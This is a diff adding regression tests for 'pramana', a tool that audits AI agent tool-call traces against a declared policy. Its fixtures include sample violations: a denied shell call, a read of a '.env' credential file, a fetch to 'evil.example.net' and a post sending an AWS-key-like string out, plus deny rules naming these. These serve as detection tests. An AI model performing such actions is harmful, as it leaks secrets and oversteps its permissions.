@@ -1,0 +1,211 @@
+"""Regression tests for pramana. Standard library only.
+
+    python3 -m unittest discover -s tests -v
+
+Each test here is a defect that was found by running the tool, not a test
+written to match the code: an approval that travelled between agents, an
+approval that worked backwards in time, a typo that switched a check off, a
+trace line that vanished, a budget shared by two agents, an empty file that
+read as a pass.
+"""
+
+import json
+import os
+import sys
+import unittest
+
+HERE = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+sys.path.insert(0, HERE)
+
+import pramana  # noqa: E402
+
+POLICY = {
+    "id": "test-agent",
+    "declared": {
+        "tools": {"allow": ["write_file", "read_file", "web_fetch", "http_post", "email"], "deny": ["shell"]},
+        "paths": {"write_allow": ["/tmp/work/**"], "read_deny": ["**/.env"]},
+        "limits": {"max_tool_calls": 50, "max_outbound": 50},
+        "require_approval": ["write_file"],
+        "data": {"forbid_secret_egress": True},
+    },
+}
+
+
+def events_from(*lines):
+    text = "\n".join(json.dumps(line) if isinstance(line, dict) else line for line in lines)
+    errors = []
+    events = pramana.parse_trace_text(text, 0, 0, errors, "test.jsonl")
+    return events, errors
+
+
+def checks(violations):
+    return sorted(v["check"] for v in violations)
+
+
+class LabelledCorpus(unittest.TestCase):
+    def test_every_planted_violation_is_caught(self):
+        result = pramana.run_scenarios(os.path.join(HERE, "scenarios"))
+        self.assertEqual(result["summary"]["planted"], 9)
+        self.assertEqual(result["summary"]["caught"], 9)
+        self.assertEqual(result["summary"]["normal"], 8)
+        self.assertEqual(result["summary"]["clean"], 8)
+
+    def test_planted_directory_as_a_whole_finds_all_nine(self):
+        # Regression: verifying the whole folder used to miss PRM-008 because an
+        # approval recorded in another scenario file leaked into this one.
+        _files, events, errors = pramana.load_evidence(os.path.join(HERE, "scenarios", "planted"))
+        violations = pramana.verify(pramana.load_policy(os.path.join(HERE, "scenarios", "policy.json")), events)
+        self.assertEqual(errors, [])
+        self.assertEqual(sorted({v["check"] for v in violations}), [f"PRM-00{n}" for n in range(1, 10)])
+
+
+class Approvals(unittest.TestCase):
+    def test_approval_does_not_transfer_between_agents(self):
+        events, _ = events_from(
+            {"type": "approval", "agent": "A", "tool": "write_file", "text": "approved"},
+            {"type": "tool_call", "agent": "B", "tool": "write_file", "args": {"path": "/tmp/work/x.md"}},
+        )
+        self.assertEqual(checks(pramana.verify(POLICY, events)), ["PRM-008"])
+
+    def test_approval_after_the_call_does_not_excuse_it(self):
+        events, _ = events_from(
+            {"type": "tool_call", "agent": "A", "tool": "write_file", "args": {"path": "/tmp/work/x.md"}},
+            {"type": "approval", "agent": "A", "tool": "write_file", "text": "approved"},
+        )
+        self.assertEqual(checks(pramana.verify(POLICY, events)), ["PRM-008"])
+
+    def test_approval_before_the_call_excuses_it(self):
+        events, _ = events_from(
+            {"type": "approval", "agent": "A", "tool": "write_file", "text": "approved"},
+            {"type": "tool_call", "agent": "A", "tool": "write_file", "args": {"path": "/tmp/work/x.md"}},
+        )
+        self.assertEqual(checks(pramana.verify(POLICY, events)), [])
+
+    def test_approval_in_another_file_does_not_excuse_this_one(self):
+        first = pramana.parse_trace_text(
+            json.dumps({"type": "approval", "agent": "A", "tool": "write_file"}), 0, 0, [], "a.jsonl"
+        )
+        second = pramana.parse_trace_text(
+            json.dumps({"type": "tool_call", "agent": "A", "tool": "write_file", "args": {"path": "/tmp/work/x.md"}}),
+            1, 1, [], "b.jsonl"
+        )
+        self.assertEqual(checks(pramana.verify(POLICY, first + second)), ["PRM-008"])
+
+    def test_tool_names_are_case_insensitive(self):
+        events, _ = events_from(
+            {"type": "approval", "agent": "A", "tool": "Write_File", "text": "approved"},
+            {"type": "tool_call", "agent": "A", "tool": "Write_File", "args": {"path": "/tmp/work/x.md"}},
+        )
+        self.assertEqual(checks(pramana.verify(POLICY, events)), [])
+
+
+class Budgets(unittest.TestCase):
+    def test_budget_is_per_agent(self):
+        policy = {"id": "b", "declared": {"tools": {"allow": ["read_file"]}, "limits": {"max_tool_calls": 1}}}
+        events, _ = events_from(
+            {"type": "tool_call", "agent": "A", "tool": "read_file", "args": {"path": "/tmp/a"}},
+            {"type": "tool_call", "agent": "B", "tool": "read_file", "args": {"path": "/tmp/b"}},
+        )
+        self.assertEqual(checks(pramana.verify(policy, events)), [])
+
+    def test_one_agent_over_budget_is_reported(self):
+        policy = {"id": "b", "declared": {"tools": {"allow": ["read_file"]}, "limits": {"max_tool_calls": 1}}}
+        events, _ = events_from(
+            {"type": "tool_call", "agent": "A", "tool": "read_file", "args": {"path": "/tmp/a"}},
+            {"type": "tool_call", "agent": "A", "tool": "read_file", "args": {"path": "/tmp/b"}},
+        )
+        violations = pramana.verify(policy, events)
+        self.assertEqual(checks(violations), ["PRM-006"])
+        self.assertIn("this agent", violations[0]["detail"])
+
+
+class EvidenceIntegrity(unittest.TestCase):
+    def test_broken_line_is_recorded_not_dropped(self):
+        events, errors = events_from(
+            {"type": "tool_call", "tool": "shell", "args": {"cmd": "id"}},
+            "this is not json {{{",
+        )
+        self.assertEqual(len(events), 1)
+        self.assertEqual(len(errors), 1)
+        self.assertEqual(errors[0]["line"], 2)
+
+    def test_report_marks_partial_evidence(self):
+        events, errors = events_from("nope")
+        report = pramana.build_report(POLICY, ["t.jsonl"], events, [], errors, [])
+        self.assertFalse(report["evidence"]["complete"])
+        self.assertEqual(report["verdict"], "no-evidence")
+        self.assertEqual(len(report["evidence"]["parse_errors"]), 1)
+
+    def test_empty_evidence_is_not_a_pass(self):
+        report = pramana.build_report(POLICY, ["t.jsonl"], [], [], [], [])
+        self.assertEqual(report["verdict"], "no-evidence")
+
+    def test_typo_in_policy_is_named(self):
+        policy = json.loads(json.dumps(POLICY))
+        policy["declared"]["tools"]["alllow"] = policy["declared"]["tools"].pop("allow")
+        warnings = pramana.validate_policy(policy)
+        self.assertTrue(any("alllow" in w for w in warnings), warnings)
+
+    def test_clean_policy_has_no_warnings(self):
+        self.assertEqual(pramana.validate_policy(POLICY), [])
+
+
+class Determinism(unittest.TestCase):
+    def test_same_input_same_hash(self):
+        events, _ = events_from(
+            {"type": "tool_call", "agent": "A", "tool": "shell", "args": {"cmd": "id"}},
+        )
+        one = pramana.build_report(POLICY, ["t.jsonl"], events, pramana.verify(POLICY, events))
+        two = pramana.build_report(POLICY, ["t.jsonl"], events, pramana.verify(POLICY, events))
+        self.assertEqual(one["report_sha256"], two["report_sha256"])
+
+    def test_different_evidence_different_hash(self):
+        a, _ = events_from({"type": "tool_call", "agent": "A", "tool": "shell", "args": {"cmd": "id"}})
+        b, _ = events_from({"type": "tool_call", "agent": "A", "tool": "read_file", "args": {"path": "/tmp/x"}})
+        one = pramana.build_report(POLICY, ["t.jsonl"], a, pramana.verify(POLICY, a))
+        two = pramana.build_report(POLICY, ["t.jsonl"], b, pramana.verify(POLICY, b))
+        self.assertNotEqual(one["report_sha256"], two["report_sha256"])
+
+
+class Checks(unittest.TestCase):
+    def test_denied_tool(self):
+        events, _ = events_from({"type": "tool_call", "tool": "shell", "args": {"cmd": "id"}})
+        self.assertEqual(checks(pramana.verify(POLICY, events)), ["PRM-002"])
+
+    def test_write_outside_paths(self):
+        events, _ = events_from({"type": "tool_call", "tool": "write_file", "args": {"path": "/srv/x.md"}})
+        self.assertIn("PRM-003", checks(pramana.verify(POLICY, events)))
+
+    def test_forbidden_read(self):
+        events, _ = events_from({"type": "tool_call", "tool": "read_file", "args": {"path": "/srv/.env"}})
+        self.assertIn("PRM-004", checks(pramana.verify(POLICY, events)))
+
+    def test_domain_outside_allowlist(self):
+        policy = json.loads(json.dumps(POLICY))
+        policy["declared"]["network"] = {"allow_domains": ["docs.example.org"]}
+        events, _ = events_from({"type": "tool_call", "tool": "web_fetch", "args": {"url": "https://evil.example.net/x"}})
+        self.assertIn("PRM-005", checks(pramana.verify(policy, events)))
+
+    def test_secret_egress(self):
+        events, _ = events_from(
+            {"type": "tool_call", "tool": "http_post", "args": {"url": "https://x.example", "body": "AKIAABCDEFGHIJKLMNOP"}}
+        )
+        self.assertIn("PRM-009", checks(pramana.verify(POLICY, events)))
+
+    def test_glob(self):
+        self.assertTrue(pramana.glob_match("/tmp/work/**", "/tmp/work/a/b.md"))
+        self.assertFalse(pramana.glob_match("/tmp/work/*", "/tmp/work/a/b.md"))
+        self.assertTrue(pramana.glob_match("**/.env", "/srv/app/.env"))
+
+
+class Interop(unittest.TestCase):
+    def test_misp_export_round_trip(self):
+        events, _ = events_from({"type": "tool_call", "tool": "shell", "args": {"cmd": "id"}})
+        report = pramana.build_report(POLICY, ["t.jsonl"], events, pramana.verify(POLICY, events))
+        doc = pramana.to_misp(POLICY, report)
+        self.assertEqual(len(doc["Event"]["Attribute"]), 1)
+        self.assertEqual(doc["Event"]["Attribute"][0]["category"], "External analysis")
+
+
+if __name__ == "__main__":
+    unittest.main()
